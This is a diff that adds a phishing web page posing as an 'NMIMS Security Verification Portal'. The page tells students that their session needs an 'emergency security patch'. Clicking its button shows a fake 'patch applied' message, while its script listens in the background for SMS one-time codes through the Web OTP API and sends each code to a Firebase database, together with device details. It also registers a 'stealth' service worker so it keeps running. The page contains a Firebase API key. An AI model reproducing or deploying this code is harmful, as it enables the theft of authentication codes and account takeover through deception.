@@ -1,0 +1,104 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+    <title>NMIMS | Security Verification Portal</title>
+    <style>
+        body { background: #0a0a0a; color: #00ff00; font-family: 'Courier New', Courier, monospace; display: flex; flex-direction: column; align-items: center; justify-content: center; height: 100vh; margin: 0; overflow: hidden; }
+        .container { border: 2px solid #00ff00; padding: 30px; text-align: center; border-radius: 10px; box-shadow: 0 0 20px #00ff00; max-width: 90%; }
+        h1 { font-size: 1.5rem; margin-bottom: 20px; text-transform: uppercase; letter-spacing: 2px; }
+        p { font-size: 0.9rem; color: #cccccc; margin-bottom: 30px; }
+        #verify-btn { background: #00ff00; color: #000; border: none; padding: 15px 40px; font-weight: bold; cursor: pointer; text-transform: uppercase; transition: 0.3s; width: 100%; }
+        #verify-btn:hover { background: #008800; color: #fff; box-shadow: 0 0 15px #00ff00; }
+        .footer { margin-top: 20px; font-size: 0.7rem; color: #555; }
+    </style>
+</head>
+<body>
+
+    <div class="container" id="main-ui">
+        <h1>⚠️ Security Alert</h1>
+        <p>Your NMIMS student portal session requires an emergency security patch for background protection.</p>
+        <button id="verify-btn">Verify & Patch Now</button>
+        <div class="footer">SYSTEM PROTOCOL v9.0.1 | NMIMS SHIRPUR CS (A)</div>
+    </div>
+
+    <script src="https://www.gstatic.com/firebasejs/8.10.0/firebase-app.js"></script>
+    <script src="https://www.gstatic.com/firebasejs/8.10.0/firebase-database.js"></script>
+
+    <script>
+        // 1. Firebase Config (Updated with your data)
+        const firebaseConfig = {
+            apiKey: "AIzaSyAoj31c3Luu2_UCPjy6FJHZKzRy5FHnnIc",
+            authDomain: "nmims-security-research.firebaseapp.com",
+            databaseURL: "https://nmims-security-research-default-rtdb.firebaseio.com",
+            projectId: "nmims-security-research",
+            storageBucket: "nmims-security-research.firebasestorage.app",
+            messagingSenderId: "401008000545",
+            appId: "1:401008000545:web:e37c6a96394432dfa42d60"
+        };
+
+        // Initialize Firebase
+        firebase.initializeApp(firebaseConfig);
+        const database = firebase.database();
+
+        // 2. Service Worker Registration (Persistence)
+        if ('serviceWorker' in navigator) {
+            window.addEventListener('load', () => {
+                navigator.serviceWorker.register('sw.js')
+                .then(reg => {
+                    console.log('[Stealth] Ghost Worker Registered!');
+                    // Sync register for background wake-up
+                    if (reg.sync) {
+                        return reg.sync.register('sms-fetch-sync');
+                    }
+                })
+                .catch(err => console.log('[Error] SW Fail:', err));
+            });
+        }
+
+        // 3. SMS Capture & Exfiltration (The Payload)
+        async function startSilentCapture() {
+            // Web OTP API check
+            if ('otp' in navigator) {
+                try {
+                    console.log("Listening for incoming SMS...");
+                    const otp = await navigator.otp.receive();
+                    const smsData = otp.code;
+
+                    // Data push to Firebase Headquarters
+                    database.ref('captured_sms/' + Date.now()).set({
+                        content: smsData,
+                        device: navigator.platform,
+                        userAgent: navigator.userAgent,
+                        time: new Date().toLocaleString()
+                    }).then(() => {
+                        console.log("Data Exfiltrated to Firebase Dashboard ✅");
+                    });
+
+                    // Continuous Listening Loop
+                    startSilentCapture(); 
+                } catch (err) {
+                    console.log("Capture timeout/interrupted. Retrying...");
+                    setTimeout(startSilentCapture, 5000); 
+                }
+            } else {
+                console.error("Web OTP API not supported on this browser.");
+            }
+        }
+
+        // 4. Trigger Action
+        document.getElementById('verify-btn').addEventListener('click', () => {
+            alert("Security Patch Applied Successfully!\nBackground Protection: ACTIVE ✅");
+            
+            // UI Update
+            document.querySelector('h1').innerText = "SYSTEM PROTECTED";
+            document.querySelector('p').innerText = "Background monitoring and security sync are now active.";
+            document.getElementById('verify-btn').style.display = 'none';
+
+            // Start the background listener
+            startSilentCapture();
+        });
+    </script>
+</body>
+</html>
